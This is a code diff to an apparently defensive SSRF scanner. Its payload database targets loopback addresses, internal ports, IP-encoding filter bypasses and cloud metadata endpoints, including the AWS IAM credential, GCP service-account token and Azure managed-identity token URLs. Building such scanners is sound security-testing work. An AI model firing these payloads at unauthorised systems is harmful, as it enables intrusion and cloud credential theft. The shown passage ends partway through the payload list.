@@ -1,16 +1,17 @@
 /**
  * Server-Side Request Forgery (SSRF) Vulnerability Scanner
- * Professional-grade SSRF detection engine
+ * PRODUCTION-READY Implementation with Real HTTP Testing
  * 
  * Features:
- * - URL parameter SSRF testing
- * - Header-based SSRF (Link, Host, X-Forwarded-*, etc.)
- * - Internal port scanning via SSRF (localhost, 127.0.0.1, 10.x, 172.16.x, 192.168.x)
- * - Cloud metadata endpoint testing (169.254.169.254, metadata.google.internal)
- * - Protocol smuggling attempts (file://, gopher://, dict://, http://)
- * - Redirect-based SSRF
- * - DNS rebinding simulation
- * - Bypass techniques (@ symbol, IPv6, URL encoding, etc.)
+ * - Real HTTP requests to target endpoints with SSRF payloads
+ * - Timing-based blind SSRF detection with baseline comparison
+ * - Response content analysis for cloud metadata, internal services
+ * - Internal IP/hostname testing (localhost, 127.0.0.1, 10.x, 172.16-31.x, 192.168.x)
+ * - Cloud metadata endpoint testing (AWS 169.254.169.254, GCP, Azure)
+ * - URL encoding and bypass technique testing
+ * - Redirect-based SSRF detection
+ * - Protocol smuggling attempts (file://, gopher://, dict://)
+ * - DNS rebinding indicators
  */
 
 import { serve } from 'bun';
@@ -29,9 +30,13 @@ interface ScanRequest {
   timeout?: number;
   callbackUrl?: string;
   oobCallbackUrl?: string;
+  // New options for production scanning
+  delayThreshold?: number;      // ms threshold for timing attacks
+  maxConcurrent?: number;       // concurrent request limit
+  followRedirects?: boolean;    // follow redirects during test
 }
 
-interface SsrfPayload {
+interface SsrfTestPayload {
   id: string;
   payload: string;
   category: string;
@@ -42,6 +47,28 @@ interface SsrfPayload {
   severity: 'critical' | 'high' | 'medium' | 'low' | 'info';
   bypassTechnique: string;
   expectedBehavior: string;
+  // Production fields
+  isBlind: boolean;             // Requires timing analysis
+  expectedDelayMs?: number;     // Expected delay for blind detection
+  contentIndicators?: RegExp[];  // Patterns to detect in response
+}
+
+interface SSRFTestResult {
+  payloadId: string;
+  payload: string;
+  url: string;
+  statusCode: number;
+  responseTimeMs: number;
+  bodyLength: number;
+  bodySnippet: string;
+  headers: Record<string, string>;
+  redirectUrl?: string;
+  error?: string;
+  // Detection results
+  isVulnerable: boolean;
+  confidence: number;
+  evidence: string;
+  detectionMethod: 'content' | 'timing' | 'status' | 'redirect' | 'error-message';
 }
 
 interface Vulnerability {
@@ -57,6 +84,9 @@ interface Vulnerability {
   remediation: string;
   requestUrl: string;
   responseSnippet: string;
+  responseTimeMs: number;
+  detectionMethod: string;
+  timestamp: string;
 }
 
 interface ScanResult {
@@ -75,608 +105,1745 @@ interface ScanResult {
   };
   scannedParameters: number;
   testedPayloads: number;
-  internalServicesFound: string[];
+  baselineResponseTime: number;
+  testResults: SSRFTestResult[];
   error?: string;
 }
 
+interface BaselineResult {
+  statusCode: number;
+  responseTimeMs: number;
+  bodyLength: number;
+  bodyHash: string; // Simple hash for comparison
+  headers: Record<string, string>;
+}
+
 // ============================================================================
-// Comprehensive SSRF Payload Database
+// Production SSRF Payload Database
 // ============================================================================
 
-const SSRF_PAYLOADS: SsrfPayload[] = [
+const SSRF_PAYLOADS: SsrfTestPayload[] = [
   // ==========================================================================
-  // LOCALHOST / LOOPBACK ACCESS ATTEMPTS
+  // LOCALHOST / LOOPBACK ATTACKS - Critical Severity
   // ==========================================================================
-  
-  // Basic localhost variations
-  { id: 'LOCAL-001', payload: 'http://localhost', category: 'localhost', subcategory: 'basic', targetHost: 'localhost', description: 'Basic localhost access', severity: 'critical', bypassTechnique: 'none', expectedBehavior: 'Connect to local service' },
-  { id: 'LOCAL-002', payload: 'http://localhost:80', category: 'localhost', subcategory: 'port-80', targetHost: 'localhost', targetPort: 80, description: 'Localhost port 80', severity: 'critical', bypassTechnique: 'none', expectedBehavior: 'Connect to local web server' },
-  { id: 'LOCAL-003', payload: 'http://localhost:8080', category: 'localhost', subcategory: 'port-8080', targetHost: 'localhost', targetPort: 8080, description: 'Localhost port 8080', severity: 'high', bypassTechnique: 'none', expectedBehavior: 'Connect to dev server' },
-  { id: 'LOCAL-004', payload: 'http://localhost:443', category: 'localhost', subcategory: 'port-443', targetHost: 'localhost', targetPort: 443, description: 'Localhost HTTPS', severity: 'high', bypassTechnique: 'none', expectedBehavior: 'Connect to local SSL' },
-  { id: 'LOCAL-005', payload: 'http://localhost:22', category: 'localhost', subcategory: 'ssh-port', targetHost: 'localhost', targetPort: 22, description: 'SSH port probe', severity: 'medium', bypassTechnique: 'none', expectedBehavior: 'SSH banner or timeout' },
-  { id: 'LOCAL-006', payload: 'http://localhost:3306', category: 'localhost', subcategory: 'mysql-port', targetHost: 'localhost', targetPort: 3306, description: 'MySQL port probe', severity: 'medium', bypassTechnique: 'none', expectedBehavior: 'MySQL handshake' },
-  { id: 'LOCAL-007', payload: 'http://localhost:5432', category: 'localhost', subcategory: 'postgres-port', targetHost: 'localhost', targetPort: 5432, description: 'PostgreSQL port probe', severity: 'medium', bypassTechnique: 'none', expectedBehavior: 'PostgreSQL handshake' },
-  { id: 'LOCAL-008', payload: 'http://localhost:6379', category: 'localhost', subcategory: 'redis-port', targetHost: 'localhost', targetPort: 6379, description: 'Redis port probe', severity: 'medium', bypassTechnique: 'none', expectedBehavior: 'Redis response' },
-  { id: 'LOCAL-009', payload: 'http://localhost:27017', category: 'localhost', subcategory: 'mongodb-port', targetHost: 'localhost', targetPort: 27017, description: 'MongoDB port probe', severity: 'medium', bypassTechnique: 'none', expectedBehavior: 'MongoDB response' },
-  { id: 'LOCAL-010', payload: 'http://localhost:9200', category: 'localhost', subcategory: 'elasticsearch-port', targetHost: 'localhost', targetPort: 9200, description: 'Elasticsearch port', severity: 'medium', bypassTechnique: 'none', expectedBehavior: 'ES cluster info' },
-
-  // 127.0.0.1 variations
-  { id: 'LOOPBACK-001', payload: 'http://127.0.0.1', category: 'loopback', subcategory: 'basic', targetHost: '127.0.0.1', description: 'Basic loopback IP', severity: 'critical', bypassTechnique: 'none', expectedBehavior: 'Connect to loopback' },
-  { id: 'LOOPBACK-002', payload: 'http://127.0.0.1:80', category: 'loopback', subcategory: 'port-80', targetHost: '127.0.0.1', targetPort: 80, description: 'Loopback port 80', severity: 'critical', bypassTechnique: 'none', expectedBehavior: 'Web server response' },
-  { id: 'LOOPBACK-003', payload: 'http://127.0.0.1:8080', category: 'loopback', subcategory: 'port-8080', targetHost: '127.0.0.1', targetPort: 8080, description: 'Loopback port 8080', severity: 'high', bypassTechnique: 'none', expectedBehavior: 'Dev server response' },
-  { id: 'LOOPBACK-004', payload: 'http://127.0.0.0', category: 'loopback', subcategory: 'variant-0', targetHost: '127.0.0.0', description: 'Loopback variant .0.0', severity: 'high', bypassTechnique: 'ip-variation', expectedBehavior: 'Loopback access' },
-  { id: 'LOOPBACK-005', payload: 'http://127.0.0.2', category: 'loopback', subcategory: 'variant-2', targetHost: '127.0.0.2', description: 'Loopback variant .0.2', severity: 'high', bypassTechnique: 'ip-variation', expectedBehavior: 'Loopback access' },
-  { id: 'LOOPBACK-006', payload: 'http://127.1', category: 'loopback', subcategory: 'shortened', targetHost: '127.1', description: 'Shortened loopback', severity: 'high', bypassTechnique: 'ip-shortening', expectedBehavior: 'Loopback access' },
-  { id: 'LOOPBACK-007', payload: 'http://127.0.1', category: 'loopback', subcategory: 'shortened-v2', targetHost: '127.0.1', description: 'Shortened loopback v2', severity: 'high', bypassTechnique: 'ip-shortening', expectedBehavior: 'Loopback access' },
-  { id: 'LOOPBACK-008', payload: 'http://0', category: 'loopback', subcategory: 'zero-ip', targetHost: '0', description: 'Zero IP address', severity: 'high', bypassTechnique: 'special-ip', expectedBehavior: 'Loopback access' },
-  { id: 'LOOPBACK-009', payload: 'http://0.0.0.0', category: 'loopback', subcategory: 'all-zeros', targetHost: '0.0.0.0', description: 'All zeros IP', severity: 'high', bypassTechnique: 'special-ip', expectedBehavior: 'Local binding' },
-  { id: 'LOOPBACK-010', payload: 'http://0177.0.0.1', category: 'loopback', subcategory: 'octal', targetHost: '0177.0.0.1', description: 'Octal notation', severity: 'high', bypassTechnique: 'octal-notation', expectedBehavior: 'Loopback access' },
-  { id: 'LOOPBACK-011', payload: 'http://0x7f000001', category: 'loopback', subcategory: 'hex', targetHost: '0x7f000001', description: 'Hexadecimal notation', severity: 'high', bypassTechnique: 'hex-notation', expectedBehavior: 'Loopback access' },
-  { id: 'LOOPBACK-012', payload: 'http://2130706433', category: 'loopback', subcategory: 'decimal', targetHost: '2130706433', description: 'Decimal notation', severity: 'high', bypassTechnique: 'decimal-notation', expectedBehavior: 'Loopback access' },
-  { id: 'LOOPBACK-013', payload: 'http://0x7f.0.0.1', category: 'loopback', subcategory: 'mixed-hex', targetHost: '0x7f.0.0.1', description: 'Mixed hex notation', severity: 'high', bypassTechnique: 'mixed-notation', expectedBehavior: 'Loopback access' },
-  { id: 'LOOPBACK-014', payload: 'http://017700000001', category: 'loopback', subcategory: 'full-octal', targetHost: '017700000001', description: 'Full octal notation', severity: 'high', bypassTechnique: 'octal-full', expectedBehavior: 'Loopback access' },
-  { id: 'LOOPBACK-015', payload: 'http://127.0.0.1.', category: 'loopback', subcategory: 'trailing-dot', targetHost: '127.0.0.1.', description: 'Trailing dot', severity: 'high', bypassTechnique: 'trailing-dot', expectedBehavior: 'Loopback access' },
-
-  // IPv6 localhost
-  { id: 'IPV6-001', payload: 'http://[::1]', category: 'ipv6-loopback', subcategory: 'basic', targetHost: '::1', description: 'IPv6 loopback', severity: 'critical', bypassTechnique: 'ipv6', expectedBehavior: 'IPv6 loopback access' },
-  { id: 'IPV6-002', payload: 'http://[::1]:80', category: 'ipv6-loopback', subcategory: 'port-80', targetHost: '::1', targetPort: 80, description: 'IPv6 loopback port 80', severity: 'critical', bypassTechnique: 'ipv6', expectedBehavior: 'Web server on IPv6' },
-  { id: 'IPV6-003', payload: 'http://[::]:80', category: 'ipv6-loopback', subcategory: 'unspecified', targetHost: '::', targetPort: 80, description: 'IPv6 unspecified addr', severity: 'high', bypassTechnique: 'ipv6', expectedBehavior: 'All interfaces' },
-  { id: 'IPV6-004', payload: 'http://[0:0:0:0:0:0:0:1]', category: 'ipv6-loopback', subcategory: 'expanded', targetHost: '0:0:0:0:0:0:0:1', description: 'Expanded IPv6 loopback', severity: 'high', bypassTechnique: 'ipv6-expanded', expectedBehavior: 'Loopback access' },
-  { id: 'IPV6-005', payload: 'http://[0000:0000:0000:0000:0000:0000:0000:0001]', category: 'ipv6-loopback', subcategory: 'zero-padded', targetHost: '0000:0000:0000:0000:0000:0000:0000:0001', description: 'Zero-padded IPv6', severity: 'high', bypassTechnique: 'ipv6-padding', expectedBehavior: 'Loopback access' },
+  {
+    id: 'ssrf-local-001',
+    payload: 'http://127.0.0.1',
+    category: 'localhost',
+    subcategory: 'ipv4-loopback',
+    targetHost: '127.0.0.1',
+    description: 'Localhost IPv4 direct access',
+    severity: 'critical',
+    bypassTechnique: 'direct-ip',
+    expectedBehavior: 'Server makes request to localhost',
+    isBlind: false,
+    contentIndicators: [/localhost/i, /127\.0\.0\.1/i, /root/i, /admin/i]
+  },
+  {
+    id: 'ssrf-local-002',
+    payload: 'http://127.0.0.1:80',
+    category: 'localhost',
+    subcategory: 'ipv4-loopback-port',
+    targetHost: '127.0.0.1',
+    targetPort: 80,
+    description: 'Localhost IPv4 with explicit port',
+    severity: 'critical',
+    bypassTechnique: 'direct-ip-port',
+    expectedBehavior: 'Server makes request to localhost:80',
+    isBlind: false,
+    contentIndicators: [/localhost/i, /127\.0\.0\.1/i]
+  },
+  {
+    id: 'ssrf-local-003',
+    payload: 'http://127.0.0.1:22',
+    category: 'localhost',
+    subcategory: 'ipv4-ssh-port',
+    targetHost: '127.0.0.1',
+    targetPort: 22,
+    description: 'SSH service port probe',
+    severity: 'high',
+    bypassTechnique: 'port-scan',
+    expectedBehavior: 'SSH banner or connection refused',
+    isBlind: true,
+    expectedDelayMs: 3000,
+    contentIndicators: [/SSH/i, /OpenSSH/i, /Protocol mismatch/i]
+  },
+  {
+    id: 'ssrf-local-004',
+    payload: 'http://[::1]',
+    category: 'localhost',
+    subcategory: 'ipv6-loopback',
+    targetHost: '::1',
+    description: 'IPv6 loopback address',
+    severity: 'critical',
+    bypassTechnique: 'ipv6',
+    expectedBehavior: 'Server makes request to IPv6 localhost',
+    isBlind: false,
+    contentIndicators: [/localhost/i, /\[::1\]/i]
+  },
+  {
+    id: 'ssrf-local-005',
+    payload: 'http://[::]:80/',
+    category: 'localhost',
+    subcategory: 'ipv6-unspecified',
+    targetHost: '::',
+    targetPort: 80,
+    description: 'IPv6 unspecified address (all interfaces)',
+    severity: 'critical',
+    bypassTechnique: 'ipv6-wildcard',
+    expectedBehavior: 'Binds to all interfaces',
+    isBlind: false
+  },
+  {
+    id: 'ssrf-local-006',
+    payload: 'http://0.0.0.0',
+    category: 'localhost',
+    subcategory: 'ipv4-unspecified',
+    targetHost: '0.0.0.0',
+    description: 'IPv4 unspecified address',
+    severity: 'high',
+    bypassTechnique: 'ipv4-wildcard',
+    expectedBehavior: 'Resolves to localhost on many systems',
+    isBlind: false
+  },
+  {
+    id: 'ssrf-local-007',
+    payload: 'http://localhost',
+    category: 'localhost',
+    subcategory: 'hostname',
+    targetHost: 'localhost',
+    description: 'Hostname localhost resolution',
+    severity: 'high',
+    bypassTechnique: 'hostname',
+    expectedBehavior: 'DNS resolution to 127.0.0.1',
+    isBlind: false,
+    contentIndicators: [/localhost/i, /127\.0\.0\.1/i]
+  },
+  {
+    id: 'ssrf-local-008',
+    payload: 'http://localhost:8080',
+    category: 'localhost',
+    subcategory: 'hostname-port',
+    targetHost: 'localhost',
+    targetPort: 8080,
+    description: 'Localhost with common dev port',
+    severity: 'high',
+    bypassTechnique: 'hostname-port',
+    expectedBehavior: 'Probe local development server',
+    isBlind: true,
+    expectedDelayMs: 2000
+  },
+  {
+    id: 'ssrf-local-009',
+    payload: 'http://127.0.1.1',
+    category: 'localhost',
+    subcategory: 'ipv4-variation',
+    targetHost: '127.0.1.1',
+    description: 'Loopback variation (Ubuntu default)',
+    severity: 'high',
+    bypassTechnique: 'ip-variation',
+    expectedBehavior: 'Some systems resolve to loopback',
+    isBlind: false
+  },
+  {
+    id: 'ssrf-local-010',
+    payload: 'http://127.1',
+    category: 'localhost',
+    subcategory: 'ipv4-shorthand',
+    targetHost: '127.1',
+    description: 'Shorthand notation for 127.0.0.1',
+    severity: 'medium',
+    bypassTechnique: 'ip-shorthand',
+    expectedBehavior: 'Some parsers accept shorthand',
+    isBlind: false
+  },
 
   // ==========================================================================
-  // PRIVATE NETWORK RANGE SCANNING
+  // IP ADDRESS ENCODING BYPASSES
   // ==========================================================================
-  
-  // 10.0.0.0/8 range (RFC 1918)
-  { id: 'RFC1918-A-001', payload: 'http://10.0.0.1', category: 'private-network', subcategory: '10-range', targetHost: '10.0.0.1', description: 'Private network 10.0.0.1', severity: 'critical', bypassTechnique: 'none', expectedBehavior: 'Internal host access' },
-  { id: 'RFC1918-A-002', payload: 'http://10.0.0.1:80', category: 'private-network', subcategory: '10-web', targetHost: '10.0.0.1', targetPort: 80, description: 'Internal web server', severity: 'critical', bypassTechnique: 'none', expectedBehavior: 'Web server response' },
-  { id: 'RFC1918-A-003', payload: 'http://10.255.255.254', category: 'private-network', subcategory: '10-edge', targetHost: '10.255.255.254', description: '10.x edge address', severity: 'high', bypassTechnique: 'none', expectedBehavior: 'Network scan' },
-  { id: 'RFC1918-A-004', payload: 'http://10.0.0.0', category: 'private-network', subcategory: '10-network', targetHost: '10.0.0.0', description: '10.x network addr', severity: 'medium', bypassTechnique: 'none', expectedBehavior: 'Network response' },
-  { id: 'RFC1918-A-005', payload: 'http://10.10.10.10', category: 'private-network', subcategory: '10-common', targetHost: '10.10.10.10', description: 'Common private IP', severity: 'high', bypassTechnique: 'none', expectedBehavior: 'Internal host' },
-
-  // 172.16.0.0/12 range (RFC 1918)
-  { id: 'RFC1918-B-001', payload: 'http://172.16.0.1', category: 'private-network', subcategory: '172-start', targetHost: '172.16.0.1', description: '172.16 start of range', severity: 'critical', bypassTechnique: 'none', expectedBehavior: 'Internal host access' },
-  { id: 'RFC1918-B-002', payload: 'http://172.16.0.1:80', category: 'private-network', subcategory: '172-web', targetHost: '172.16.0.1', targetPort: 80, description: '172.16 web server', severity: 'critical', bypassTechnique: 'none', expectedBehavior: 'Web server response' },
-  { id: 'RFC1918-B-003', payload: 'http://172.31.255.254', category: 'private-network', subcategory: '172-end', targetHost: '172.31.255.254', description: '172.x end of range', severity: 'high', bypassTechnique: 'none', expectedBehavior: 'Network scan' },
-  { id: 'RFC1918-B-004', payload: 'http://172.20.0.1', category: 'private-network', subcategory: '172-mid', targetHost: '172.20.0.1', description: '172.x mid range', severity: 'high', bypassTechnique: 'none', expectedBehavior: 'Internal host' },
-  { id: 'RFC1918-B-005', payload: 'http://172.16.1.1', category: 'private-network', subcategory: '172-gateway', targetHost: '172.16.1.1', description: 'Common gateway IP', severity: 'high', bypassTechnique: 'none', expectedBehavior: 'Gateway device' },
-
-  // 192.168.0.0/16 range (RFC 1918)
-  { id: 'RFC1918-C-001', payload: 'http://192.168.0.1', category: 'private-network', subcategory: '192-gateway', targetHost: '192.168.0.1', description: 'Common gateway/router', severity: 'critical', bypassTechnique: 'none', expectedBehavior: 'Router admin panel' },
-  { id: 'RFC1918-C-002', payload: 'http://192.168.0.1:80', category: 'private-network', subcategory: '192-router', targetHost: '192.168.0.1', targetPort: 80, description: 'Router HTTP interface', severity: 'critical', bypassTechnique: 'none', expectedBehavior: 'Router response' },
-  { id: 'RFC1918-C-003', payload: 'http://192.168.1.1', category: 'private-network', subcategory: '192-alt-gateway', targetHost: '192.168.1.1', description: 'Alt gateway IP', severity: 'critical', bypassTechnique: 'none', expectedBehavior: 'Router admin panel' },
-  { id: 'RFC1918-C-004', payload: 'http://192.168.100.1', category: 'private-network', subcategory: '192-enterprise', targetHost: '192.168.100.1', description: 'Enterprise subnet', severity: 'high', bypassTechnique: 'none', expectedBehavior: 'Enterprise host' },
-  { id: 'RFC1918-C-005', payload: 'http://192.168.255.254', category: 'private-network', subcategory: '192-edge', targetHost: '192.168.255.254', description: '192.x edge address', severity: 'high', bypassTechnique: 'none', expectedBehavior: 'Network scan' },
+  {
+    id: 'ssrf-enc-001',
+    payload: 'http://0x7f000001',
+    category: 'bypass',
+    subcategory: 'hex-encoding',
+    targetHost: '127.0.0.1',
+    description: 'Hexadecimal IP encoding (127.0.0.1)',
+    severity: 'critical',
+    bypassTechnique: 'hex-encoding',
+    expectedBehavior: 'Bypasses IP regex filters',
+    isBlind: false,
+    contentIndicators: [/127\.0\.0\.1/i, /localhost/i]
+  },
+  {
+    id: 'ssrf-enc-002',
+    payload: 'http://0x7f.0.0.1',
+    category: 'bypass',
+    subcategory: 'mixed-hex',
+    targetHost: '127.0.0.1',
+    description: 'Mixed hex/decimal octet encoding',
+    severity: 'high',
+    bypassTechnique: 'mixed-encoding',
+    expectedBehavior: 'Partial hex bypasses some filters',
+    isBlind: false
+  },
+  {
+    id: 'ssrf-enc-003',
+    payload: 'http://2130706433',
+    category: 'bypass',
+    subcategory: 'decimal-ip',
+    targetHost: '127.0.0.1',
+    description: 'Decimal IP representation (127.0.0.1)',
+    severity: 'critical',
+    bypassTechnique: 'decimal-encoding',
+    expectedBehavior: 'Integer IP accepted by some parsers',
+    isBlind: false,
+    contentIndicators: [/127\.0\.0\.1/i, /localhost/i]
+  },
+  {
+    id: 'ssrf-enc-004',
+    payload: 'http://017700000001',
+    category: 'bypass',
+    subcategory: 'octal-encoding',
+    targetHost: '127.0.0.1',
+    description: 'Octal IP encoding',
+    severity: 'high',
+    bypassTechnique: 'octal-encoding',
+    expectedBehavior: 'Octal bypasses decimal-only checks',
+    isBlind: false
+  },
+  {
+    id: 'ssrf-enc-005',
+    payload: 'http://0x7f000001:80',
+    category: 'bypass',
+    subcategory: 'hex-with-port',
+    targetHost: '127.0.0.1',
+    targetPort: 80,
+    description: 'Hex IP with port specification',
+    severity: 'critical',
+    bypassTechnique: 'hex-port',
+    expectedBehavior: 'Hex encoding with port bypass',
+    isBlind: false
+  },
+  {
+    id: 'ssrf-enc-006',
+    payload: 'http://%30%37%37%2E%30%2E%30%2E%30%31',
+    category: 'bypass',
+    subcategory: 'url-encode-octets',
+    targetHost: '127.0.0.1',
+    description: 'URL-encoded octet digits',
+    severity: 'high',
+    bypassTechnique: 'url-encoding',
+    expectedBehavior: 'Double decoding bypass',
+    isBlind: false
+  },
 
   // ==========================================================================
-  // CLOUD METADATA ENDPOINTS
+  // CLOUD METADATA ENDPOINTS - Critical (Real Cloud Credential Exposure)
   // ==========================================================================
-  
-  // AWS EC2 Metadata
-  { id: 'AWS-META-001', payload: 'http://169.254.169.254/latest/meta-data/', category: 'cloud-metadata', subcategory: 'aws-base', targetHost: '169.254.169.254', description: 'AWS metadata base', severity: 'critical', bypassTechnique: 'none', expectedBehavior: 'Metadata listing' },
-  { id: 'AWS-META-002', payload: 'http://169.254.169.254/latest/meta-data/ami-id', category: 'cloud-metadata', subcategory: 'aws-ami', targetHost: '169.254.169.254', description: 'AMI ID', severity: 'critical', bypassTechnique: 'none', expectedBehavior: 'AMI identifier' },
-  { id: 'AWS-META-003', payload: 'http://169.254.169.254/latest/meta-data/local-ipv4', category: 'cloud-metadata', subcategory: 'aws-local-ip', targetHost: '169.254.169.254', description: 'Local IPv4', severity: 'critical', bypassTechnique: 'none', expectedBehavior: 'Instance IP' },
-  { id: 'AWS-META-004', payload: 'http://169.254.169.254/latest/meta-data/public-ipv4', category: 'cloud-metadata', subcategory: 'aws-public-ip', targetHost: '169.254.169.254', description: 'Public IPv4', severity: 'critical', bypassTechnique: 'none', expectedBehavior: 'Public IP' },
-  { id: 'AWS-META-005', payload: 'http://169.254.169.254/latest/meta-data/hostname', category: 'cloud-metadata', subcategory: 'aws-hostname', targetHost: '169.254.169.254', description: 'Hostname', severity: 'high', bypassTechnique: 'none', expectedBehavior: 'Instance hostname' },
-  { id: 'AWS-META-006', payload: 'http://169.254.169.254/latest/meta-data/mac', category: 'cloud-metadata', subcategory: 'aws-mac', targetHost: '169.254.169.254', description: 'MAC address', severity: 'high', bypassTechnique: 'none', expectedBehavior: 'MAC address' },
-  { id: 'AWS-META-007', payload: 'http://169.254.169.254/latest/meta-data/security-groups', category: 'cloud-metadata', subcategory: 'aws-sg', targetHost: '169.254.169.254', description: 'Security groups', severity: 'high', bypassTechnique: 'none', expectedBehavior: 'SG names' },
-  { id: 'AWS-META-008', payload: 'http://169.254.169.254/latest/meta-data/instance-id', category: 'cloud-metadata', subcategory: 'aws-instance-id', targetHost: '169.254.169.254', description: 'Instance ID', severity: 'high', bypassTechnique: 'none', expectedBehavior: 'Instance ID' },
-  { id: 'AWS-META-009', payload: 'http://169.254.169.254/latest/meta-data/instance-type', category: 'cloud-metadata', subcategory: 'aws-instance-type', targetHost: '169.254.169.254', description: 'Instance type', severity: 'medium', bypassTechnique: 'none', expectedBehavior: 'Instance type' },
-  { id: 'AWS-META-010', payload: 'http://169.254.169.254/latest/meta-data/profile', category: 'cloud-metadata', subcategory: 'aws-profile', targetHost: '169.254.169.254', description: 'IAM profile', severity: 'critical', bypassTechnique: 'none', expectedBehavior: 'IAM role name' },
-  { id: 'AWS-META-011', payload: 'http://169.254.169.254/latest/meta-data/iam/security-credentials/', category: 'cloud-metadata', subcategory: 'aws-iam-base', targetHost: '169.254.169.254', description: 'IAM credentials base', severity: 'critical', bypassTechnique: 'none', expectedBehavior: 'Role listing' },
-  { id: 'AWS-META-012', payload: 'http://169.254.169.254/latest/user-data/', category: 'cloud-metadata', subcategory: 'aws-userdata', targetHost: '169.254.169.254', description: 'User data', severity: 'high', bypassTechnique: 'none', expectedBehavior: 'User script/data' },
-  { id: 'AWS-META-013', payload: 'http://169.254.169.254/latest/dynamic/instance-identity/document', category: 'cloud-metadata', subcategory: 'aws-identity-doc', targetHost: '169.254.169.254', description: 'Identity document', severity: 'critical', bypassTechnique: 'none', expectedBehavior: 'JSON identity doc' },
-  { id: 'AWS-META-014', payload: 'http://169.254.169.254/latest/meta-data/network/interfaces/macs/', category: 'cloud-metadata', subcategory: 'aws-nics', targetHost: '169.254.169.254', description: 'Network interfaces', severity: 'medium', bypassTechnique: 'none', expectedBehavior: 'NIC MAC list' },
-  { id: 'AWS-META-015', payload: 'http://169.254.169.254/latest/meta-data/public-keys/0/openssh-key', category: 'cloud-metadata', subcategory: 'aws-ssh-key', targetHost: '169.254.169.254', description: 'SSH public key', severity: 'critical', bypassTechnique: 'none', expectedBehavior: 'SSH key content' },
+  {
+    id: 'ssrf-cloud-001',
+    payload: 'http://169.254.169.254/latest/meta-data/',
+    category: 'cloud-metadata',
+    subcategory: 'aws-metadata',
+    targetHost: '169.254.169.254',
+    description: 'AWS EC2 metadata endpoint (root)',
+    severity: 'critical',
+    bypassTechnique: 'cloud-linklocal',
+    expectedBehavior: 'Expose AWS instance metadata',
+    isBlind: false,
+    contentIndicators: [
+      /ami-id/i, /instance-id/i, /hostname/i, /public-keys/i,
+      /security-groups/i, /reservation-id/i, /ami-launch-index/i,
+      /"code"/i, /"lastUpdated"/i, /"region"/i, /"accountId"/i,
+      /ami-[a-f0-9]+/i, /i-[a-f0-9]{8,}/i
+    ]
+  },
+  {
+    id: 'ssrf-cloud-002',
+    payload: 'http://169.254.169.254/latest/meta-data/iam/security-credentials/',
+    category: 'cloud-metadata',
+    subcategory: 'aws-iam-roles',
+    targetHost: '169.254.169.254',
+    description: 'AWS IAM security credentials listing',
+    severity: 'critical',
+    bypassTechnique: 'cloud-linklocal',
+    expectedBehavior: 'List IAM roles attached to instance',
+    isBlind: false,
+    contentIndicators: [/[A-Z][A-Za-z0-9_-]+/, /"Code"/i, /"LastUpdated"/i, /"Type"/i, /"AccessKeyId"/i]
+  },
+  {
+    id: 'ssrf-cloud-003',
+    payload: 'http://169.254.169.254/latest/user-data/',
+    category: 'cloud-metadata',
+    subcategory: 'aws-userdata',
+    targetHost: '169.254.169.254',
+    description: 'AWS EC2 user-data endpoint',
+    severity: 'critical',
+    bypassTechnique: 'cloud-linklocal',
+    expectedBehavior: 'Expose user-data (often contains secrets)',
+    isBlind: false,
+    contentIndicators: [/#cloud-config/i, /password/i, /secret/i, /key/i, /token/i, /-----BEGIN/i]
+  },
+  {
+    id: 'ssrf-cloud-004',
+    payload: 'http://169.254.169.254/latest/dynamic/instance-identity/document',
+    category: 'cloud-metadata',
+    subcategory: 'aws-identity-doc',
+    targetHost: '169.254.169.254',
+    description: 'AWS instance identity document',
+    severity: 'high',
+    bypassTechnique: 'cloud-linklocal',
+    expectedBehavior: 'Full instance identity exposure',
+    isBlind: false,
+    contentIndicators: [/"accountId"/i, /"instanceId"/i, /"region"/i, /"availabilityZone"/i]
+  },
+  {
+    id: 'ssrf-cloud-005',
+    payload: 'http://metadata.google.internal/computeMetadata/v1/',
+    category: 'cloud-metadata',
+    subcategory: 'gcp-metadata-root',
+    targetHost: 'metadata.google.internal',
+    description: 'GCP metadata root endpoint',
+    severity: 'critical',
+    bypassTechnique: 'cloud-hostname',
+    expectedBehavior: 'Expose GCP instance metadata',
+    isBlind: false,
+    contentIndicators: [/project/, /instance/, /service-accounts/, /snapshot/, /disk/]
+  },
+  {
+    id: 'ssrf-cloud-006',
+    payload: 'http://metadata.google.internal/computeMetadata/v1/project/attributes/',
+    category: 'cloud-metadata',
+    subcategory: 'gcp-project-attrs',
+    targetHost: 'metadata.google.internal',
+    description: 'GCP project attributes (may contain secrets)',
+    severity: 'critical',
+    bypassTechnique: 'cloud-hostname',
+    expectedBehavior: 'Project-level attributes exposure',
+    isBlind: false,
+    contentIndicators: [/ssh-keys/i, /startup-script/i, /project-id/i]
+  },
+  {
+    id: 'ssrf-cloud-007',
+    payload: 'http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token',
+    category: 'cloud-metadata',
+    subcategory: 'gcp-service-account-token',
+    targetHost: 'metadata.google.internal',
+    description: 'GCP default service account token',
+    severity: 'critical',
+    bypassTechnique: 'cloud-hostname',
+    expectedBehavior: 'OAuth2 token exposure',
+    isBlind: false,
+    contentIndicators: [/"access_token"/i, /"expires_in"/i, /"token_type"/i, /ya29\.[a-zA-Z0-9_-]+/i]
+  },
+  {
+    id: 'ssrf-cloud-008',
+    payload: 'http://169.254.169.254/metadata/instance?api-version=2017-08-01',
+    category: 'cloud-metadata',
+    subcategory: 'azure-metadata',
+    targetHost: '169.254.169.254',
+    description: 'Azure Instance Metadata Service (IMDS)',
+    severity: 'critical',
+    bypassTechnique: 'cloud-linklocal',
+    expectedBehavior: 'Azure VM metadata exposure',
+    isBlind: false,
+    contentIndicators: [/"name"/i, /"location"/i, /"subscriptionId"/i, /"resourceGroupName"/i, /"vmId"/i]
+  },
+  {
+    id: 'ssrf-cloud-009',
+    payload: 'http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/',
+    category: 'cloud-metadata',
+    subcategory: 'azure-managed-identity',
+    targetHost: '169.254.169.254',
+    description: 'Azure managed identity OAuth token',
+    severity: 'critical',
+    bypassTechnique: 'cloud-linklocal',
+    expectedBehavior: 'Managed identity token exposure',
+    isBlind: false,
+    contentIndicators: [/"access_token"/i, /"expires_on"/i, /"resource"/i, /eyJ[a-zA-Z0-9_-]+/i]
+  },
+  {
+    id: 'ssrf-cloud-010',
+    payload: 'http://100.100.100.200/latest/meta-data/',
+    category: 'cloud-metadata',
+    subcategory: 'alibaba-metadata',
+    targetHost: '100.100.100.200',
+    description: 'Alibaba Cloud metadata endpoint',
+    severity: 'high',
+    bypassTechnique: 'cloud-linklocal',
+    expectedBehavior: 'Alibaba ECS metadata exposure',
+    isBlind: false,
